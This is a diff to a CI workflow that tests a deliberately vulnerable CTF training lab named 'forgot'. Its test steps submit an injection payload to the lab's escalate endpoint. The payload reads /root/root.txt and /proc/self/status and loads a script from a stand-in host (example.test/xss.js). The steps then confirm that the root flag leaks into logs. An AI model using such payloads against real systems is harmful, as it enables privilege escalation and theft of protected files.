@@ -5,24 +5,40 @@ on:
     branches: [lab/htb-forgot]
     paths:
       - ".github/workflows/forgot-build.yml"
-      - "labs/forgot/Dockerfile"
-      - "labs/forgot/scripts/ml_features.py"
+      - ".github/workflows/forgot-checks.yml"
+      - "labs/forgot/**"
+      - "challenges/forgot-web/**"
+      - "challenges/forgot-root/**"
+      - "catalog/machine-research.json"
+      - "catalog/web-curriculum.json"
+      - "catalog/web-competencies.json"
+      - "docs/research/HTB_FORGOT_RESEARCH.md"
+      - "docs/WEB_MACHINE_CANDIDATE_CATALOG.md"
+      - "docs/LAB_SKILL_COVERAGE.md"
+      - "docs/EXISTING_WEB_LAB_INVENTORY.md"
+      - "scripts/sync_challenge_writeups.py"
+      - "scripts/generate_lab_skill_coverage.py"
   pull_request:
     branches: [main]
     paths:
-      - "labs/forgot/.dockerignore"
-      - "labs/forgot/Dockerfile"
-      - "labs/forgot/requirements.txt"
-      - "labs/forgot/app/**"
-      - "labs/forgot/config/**"
-      - "labs/forgot/scripts/**"
-      - "labs/forgot/tests/**"
-      - "labs/forgot/flags/**"
       - ".github/workflows/forgot-build.yml"
+      - ".github/workflows/forgot-checks.yml"
+      - "labs/forgot/**"
+      - "challenges/forgot-web/**"
+      - "challenges/forgot-root/**"
+      - "catalog/machine-research.json"
+      - "catalog/web-curriculum.json"
+      - "catalog/web-competencies.json"
+      - "docs/research/HTB_FORGOT_RESEARCH.md"
+      - "docs/WEB_MACHINE_CANDIDATE_CATALOG.md"
+      - "docs/LAB_SKILL_COVERAGE.md"
+      - "docs/EXISTING_WEB_LAB_INVENTORY.md"
+      - "scripts/sync_challenge_writeups.py"
+      - "scripts/generate_lab_skill_coverage.py"
   workflow_dispatch:
 
 concurrency:
-  group: forgot-full-${{ github.event.pull_request.number || github.ref }}
+  group: ${{ github.event.pull_request.number || github.ref }}
   cancel-in-progress: true
 
 permissions:
@@ -34,6 +50,11 @@ jobs:
     timeout-minutes: 45
     steps:
       - uses: actions/checkout@v4
+      - name: Verify Flag, Challenge and generated Writeup consistency
+        run: |
+          set -euo pipefail
+          python labs/forgot/tests/manifest_check.py
+          python scripts/sync_challenge_writeups.py --lab forgot --check
       - uses: docker/setup-buildx-action@v3
       - name: Build single-container target
         run: docker buildx build --load --pull -f labs/forgot/Dockerfile -t ttp-forgot:ci labs/forgot
@@ -148,6 +169,7 @@ jobs:
           hello=print('TTP_ROOT_CONTEXT '+open('/proc/self/status').read().split('Uid:')[1].splitlines()[0]+' TTP_ROOT_READ_CANARY '+open('/tmp/forgot-root-canary').read().strip()+' TTP_ROOT_FLAG_SHA256 '+__import__('hashlib').sha256(open('/root/root.txt','rb').read()).hexdigest())#<script src='http://example.test/xss.js'></script>
           PAYLOAD
           )"
+          flag_probe="$(cat labs/forgot/tests/root_probe.txt)"
           curl -fsS -b /tmp/forgot-cookies.txt -c /tmp/forgot-cookies.txt \
             -H 'Host: forgot.trytopwn.test' \
             --data-urlencode 'issue=Support portal question' \
@@ -155,6 +177,13 @@ jobs:
             --data-urlencode "reason=$root_probe" \
             -L http://127.0.0.1:18080/escalate -o /tmp/forgot-root-review-submit.html
           grep -qi 'queued for administrator review' /tmp/forgot-root-review-submit.html
+          curl -fsS -b /tmp/forgot-cookies.txt -c /tmp/forgot-cookies.txt \
+            -H 'Host: forgot.trytopwn.test' \
+            --data-urlencode 'issue=Support portal question' \
+            --data-urlencode 'link=http://forgot.trytopwn.test/help' \
+            --data-urlencode "reason=$flag_probe" \
+            -L http://127.0.0.1:18080/escalate -o /tmp/forgot-root-flag-review-submit.html
+          grep -qi 'queued for administrator review' /tmp/forgot-root-flag-review-submit.html
           sshpass -p "$diego_password" ssh -p 12222 \
             -o StrictHostKeyChecking=no \
             -o UserKnownHostsFile=/dev/null \
@@ -163,6 +192,8 @@ jobs:
           grep -Fq 'TTP_ROOT_READ_CANARY TTP_FORGOT_ROOT_READ_OK' /tmp/forgot-root-review.log
           expected_root_sha="$(sha256sum labs/forgot/flags/root.txt | awk '{print $1}')"
           grep -Fq "TTP_ROOT_FLAG_SHA256 $expected_root_sha" /tmp/forgot-root-review.log
+          expected_root_flag="$(tr -d '\r\n' < labs/forgot/flags/root.txt)"
+          grep -Fq "TTP_ROOT_FLAG_VALUE $expected_root_flag" /tmp/forgot-root-review.log
       - name: Verify Host-header reset visitor and external attacker callback
         run: |
           set -euo pipefail
@@ -211,13 +242,19 @@ jobs:
           root_predictions = [int(model.predict(root_X)[0]) for model in models]
           root_score = sum(w*p for w,p in zip((.175,.15,.05,.075,.25,.30),root_predictions))
           assert root_score >= .5, (root_score,root_predictions)
+          from pathlib import Path
+          flag_probe = Path("labs/forgot/tests/root_probe.txt").read_text(encoding="utf-8").strip()
+          flag_X = np.asarray([feature_vector(flag_probe)], dtype=np.float64)
+          flag_predictions = [int(model.predict(flag_X)[0]) for model in models]
+          flag_score = sum(w*p for w,p in zip((.175,.15,.05,.075,.25,.30),flag_predictions))
+          assert flag_score >= .5, (flag_score,flag_predictions)
           benign = "Please review the account report and help center page."
           benign_X = np.asarray([feature_vector(benign)], dtype=np.float64)
           benign_predictions = [int(model.predict(benign_X)[0]) for model in models]
           benign_score = sum(w*p for w,p in zip((.175,.15,.05,.075,.25,.30),benign_predictions))
           assert benign_score < .5, (benign_score,benign_predictions)
           print("TTP_TF_PARSER_PASS", parsed["hello"])
-          print("TTP_ML_GATE_PASS", score, "root_probe:", root_score, "benign:", benign_score)
+          print("TTP_ML_GATE_PASS", score, "root_probe:", root_score, "flag_probe:", flag_score, "benign:", benign_score)
           PY
           grep -q 'TTP_TF_PARSER_PASS 42' /tmp/forgot-tensorflow-ml.log
           grep -q 'TTP_ML_GATE_PASS' /tmp/forgot-tensorflow-ml.log
